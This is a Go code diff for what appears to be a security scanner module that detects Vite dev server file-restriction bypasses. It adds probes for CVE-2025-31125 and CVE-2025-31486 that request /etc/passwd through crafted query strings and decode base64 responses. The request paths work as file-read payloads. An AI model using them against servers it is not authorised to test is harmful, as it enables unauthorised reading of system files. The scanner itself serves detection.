@@ -2,6 +2,7 @@ package apps
 
 import (
 	"context"
+	"encoding/base64"
 	"net/http"
 	"net/url"
 	"regexp"
@@ -160,7 +161,13 @@ const (
 	ruleViteDenyDoubled = "app.vite.cve-2023-34092"
 	ruleViteRawQuery    = "app.vite.cve-2025-30208"
 	ruleViteHash        = "app.vite.cve-2025-32395"
+	ruleViteInline      = "app.vite.cve-2025-31125"
+	ruleViteSVG         = "app.vite.cve-2025-31486"
 )
+
+// viteBase64 is a data URL's content in a module Vite serves for ?inline
+// and ?init: "data:application/wasm;base64,cm9vd...".
+var viteBase64 = regexp.MustCompile(`base64,([A-Za-z0-9+/=]{16,})`)
 
 // viteAllowed is the first directory of the allow list Vite's 403 page
 // names: "... outside of Vite serving allow list.<br/><br/>- /srv<br/>".
@@ -196,26 +203,34 @@ var viteModulePasswd = regexp.MustCompile(`root:[^:"\\]*:0:0:`)
 //     in the request's path (which Node passes on) skips the check, so
 //     /@fs/<allowed>/#/../../etc/passwd climbs out (the allowed directory
 //     from the list the 403 names).
+//   - CVE-2025-31125 (before 6.2.4, 6.1.3, 6.0.13, 5.4.16, 4.5.11):
+//     ?import&?inline=1.wasm?init serves a file outside the project as a
+//     base64 data URL.
+//   - CVE-2025-31486 (before 6.2.5, 6.1.4, 6.0.14, 5.4.17, 4.5.12): the same
+//     through a path with ?.svg?.wasm?init (/etc/passwd?.svg?.wasm?init).
 //
 // The last two can't be shown with HEAD (Vite refuses it there), so they
 // read /etc/passwd, after /@fs/etc/passwd itself is refused (403).
 //
 // Measured against Vite 7.3.1 (39363, 39364), 6.4.1 (39363), 4.3.8
-// (34092), 6.2.2 (30208, 32395), 6.2.3 and 6.2.5 (32395), and 7.3.2,
-// 6.4.2, 4.3.9, and 6.2.6 (fixed).
+// (34092), 6.2.2 (30208, 32395, 31125, 31486), 6.2.3 (32395, 31125,
+// 31486), 6.2.4 (32395, 31486), 6.2.5 (32395), and 7.3.2, 6.4.2, 4.3.9,
+// and 6.2.6 (fixed).
 type ViteFiles struct{}
 
 func (ViteFiles) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.vite-files",
-		Name: "Vite dev server file restrictions bypassed (CVE-2026-39363, CVE-2026-39364, CVE-2023-34092, CVE-2025-30208, CVE-2025-32395)",
+		Name: "Vite dev server file restrictions bypassed (CVE-2026-39363, CVE-2026-39364, CVE-2023-34092, CVE-2025-30208, CVE-2025-32395, CVE-2025-31125, CVE-2025-31486)",
 		Description: "On Vite dev servers, asks the HMR WebSocket's fetchModule for a file outside the project that " +
 			"doesn't exist, sends HEAD requests for denied .env files with ?raw and at //, and asks /@fs/ for " +
-			"/etc/passwd with ?raw?? and through a #: whether the server.fs restrictions are skipped.",
+			"/etc/passwd with ?raw??, through a #, with ?import&?inline=1.wasm?init, and with ?.svg?.wasm?init: " +
+			"whether the server.fs restrictions are skipped.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "node", "files"},
-		Rules:         []string{ruleViteWSRead, ruleViteDenyRead, ruleViteDenyDoubled, ruleViteRawQuery, ruleViteHash},
+		Rules: []string{ruleViteWSRead, ruleViteDenyRead, ruleViteDenyDoubled, ruleViteRawQuery, ruleViteHash,
+			ruleViteInline, ruleViteSVG},
 	}
 }
 
@@ -355,7 +370,9 @@ func probeViteDeny(ctx context.Context, env *engine.Env, base string) []finding.
 }
 
 // probeViteFS asks /@fs/ for /etc/passwd, which it must refuse, then with
-// ?raw?? (CVE-2025-30208) and through a # (CVE-2025-32395).
+// ?raw?? (CVE-2025-30208), through a # (CVE-2025-32395), with
+// ?import&?inline=1.wasm?init (CVE-2025-31125), and with ?.svg?.wasm?init
+// (CVE-2025-31486).
 func probeViteFS(ctx context.Context, env *engine.Env, base string) []finding.Finding {
 	u, err := url.Parse(base)
 	if err != nil {
@@ -389,6 +406,8 @@ func probeViteFS(ctx context.Context, env *engine.Env, base string) []finding.Fi
 	for _, try := range []struct{ rule, path, how string }{
 		{ruleViteRawQuery, fs + "/etc/passwd?raw??", "with ?raw??"},
 		{ruleViteHash, fs + allowed + "/#/" + strings.Repeat("../", strings.Count(allowed, "/")+1) + "etc/passwd", "through a # in the path"},
+		{ruleViteInline, fs + "/etc/passwd?import&?inline=1.wasm?init", "base64-encoded, with ?import&?inline=1.wasm?init"},
+		{ruleViteSVG, strings.TrimSuffix(u.Path, "/") + "/etc/passwd?.svg?.wasm?init", "base64-encoded, with ?.svg?.wasm?init"},
 	} {
 		ex := get(try.path)
 		if ex == nil || ex.Response.StatusCode != http.StatusOK {
@@ -397,6 +416,13 @@ func probeViteFS(ctx context.Context, env *engine.Env, base string) []finding.Fi
 		m := viteModulePasswd.Find(ex.Body)
 		if m == nil {
 			m = passwdLine.Find(ex.Body)
+		}
+		if m == nil {
+			if b := viteBase64.FindSubmatch(ex.Body); b != nil {
+				if dec, err := base64.StdEncoding.DecodeString(string(b[1])); err == nil {
+					m = passwdLine.Find(dec)
+				}
+			}
 		}
 		if m == nil {
 			continue
